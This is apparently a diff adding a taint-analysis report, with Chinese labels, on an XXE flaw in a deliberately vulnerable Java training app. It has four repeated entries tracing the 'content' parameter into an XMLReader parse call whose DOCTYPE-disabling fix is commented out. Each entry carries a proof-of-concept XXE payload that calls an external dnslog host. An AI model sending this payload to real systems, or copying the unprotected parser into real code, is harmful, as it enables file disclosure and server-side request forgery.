@@ -1,0 +1,100 @@
+漏洞类型:java/xxe
+
+完整链路:
+
+相关文件: src/main/java/com/best/hello/controller/XXE/XXE.java
+传播参数: content : String
+污点代码片段:     public String XMLReader(@RequestBody String content) {
+完整代码: /**
+ * @vul XMLReader
+ * @poc http://127.0.0.1:8888/XXE/XMLReader （POC）
+ * Content-Type: application/xml
+ * payload: <?xml version="1.0" encoding="utf-8"?><!DOCTYPE test [<!ENTITY xxe SYSTEM "http://0g5zvd.dnslog.cn">]><root>&xxe;</root>
+ */
+@RequestMapping(value = "/XMLReader")
+public String XMLReader(@RequestBody String content) {
+    try {
+        System.out.println(content);
+        XMLReader xmlReader = XMLReaderFactory.createXMLReader();
+        // 修复：禁用外部实体
+        // xmlReader.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);
+        xmlReader.parse(new InputSource(new StringReader(content)));
+        return "XMLReader XXE";
+    } catch (Exception e) {
+        return e.toString();
+    }
+}
+
+
+相关文件: src/main/java/com/best/hello/controller/XXE/XXE.java
+传播参数: content : String
+污点代码片段:             xmlReader.parse(new InputSource(new StringReader(content)));
+完整代码: /**
+ * @vul XMLReader
+ * @poc http://127.0.0.1:8888/XXE/XMLReader （POC）
+ * Content-Type: application/xml
+ * payload: <?xml version="1.0" encoding="utf-8"?><!DOCTYPE test [<!ENTITY xxe SYSTEM "http://0g5zvd.dnslog.cn">]><root>&xxe;</root>
+ */
+@RequestMapping(value = "/XMLReader")
+public String XMLReader(@RequestBody String content) {
+    try {
+        System.out.println(content);
+        XMLReader xmlReader = XMLReaderFactory.createXMLReader();
+        // 修复：禁用外部实体
+        // xmlReader.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);
+        xmlReader.parse(new InputSource(new StringReader(content)));
+        return "XMLReader XXE";
+    } catch (Exception e) {
+        return e.toString();
+    }
+}
+
+
+相关文件: src/main/java/com/best/hello/controller/XXE/XXE.java
+传播参数: new StringReader(...) : StringReader
+污点代码片段:             xmlReader.parse(new InputSource(new StringReader(content)));
+完整代码: /**
+ * @vul XMLReader
+ * @poc http://127.0.0.1:8888/XXE/XMLReader （POC）
+ * Content-Type: application/xml
+ * payload: <?xml version="1.0" encoding="utf-8"?><!DOCTYPE test [<!ENTITY xxe SYSTEM "http://0g5zvd.dnslog.cn">]><root>&xxe;</root>
+ */
+@RequestMapping(value = "/XMLReader")
+public String XMLReader(@RequestBody String content) {
+    try {
+        System.out.println(content);
+        XMLReader xmlReader = XMLReaderFactory.createXMLReader();
+        // 修复：禁用外部实体
+        // xmlReader.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);
+        xmlReader.parse(new InputSource(new StringReader(content)));
+        return "XMLReader XXE";
+    } catch (Exception e) {
+        return e.toString();
+    }
+}
+
+
+相关文件: src/main/java/com/best/hello/controller/XXE/XXE.java
+传播参数: new InputSource(...)
+污点代码片段:             xmlReader.parse(new InputSource(new StringReader(content)));
+完整代码: /**
+ * @vul XMLReader
+ * @poc http://127.0.0.1:8888/XXE/XMLReader （POC）
+ * Content-Type: application/xml
+ * payload: <?xml version="1.0" encoding="utf-8"?><!DOCTYPE test [<!ENTITY xxe SYSTEM "http://0g5zvd.dnslog.cn">]><root>&xxe;</root>
+ */
+@RequestMapping(value = "/XMLReader")
+public String XMLReader(@RequestBody String content) {
+    try {
+        System.out.println(content);
+        XMLReader xmlReader = XMLReaderFactory.createXMLReader();
+        // 修复：禁用外部实体
+        // xmlReader.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);
+        xmlReader.parse(new InputSource(new StringReader(content)));
+        return "XMLReader XXE";
+    } catch (Exception e) {
+        return e.toString();
+    }
+}
+
+
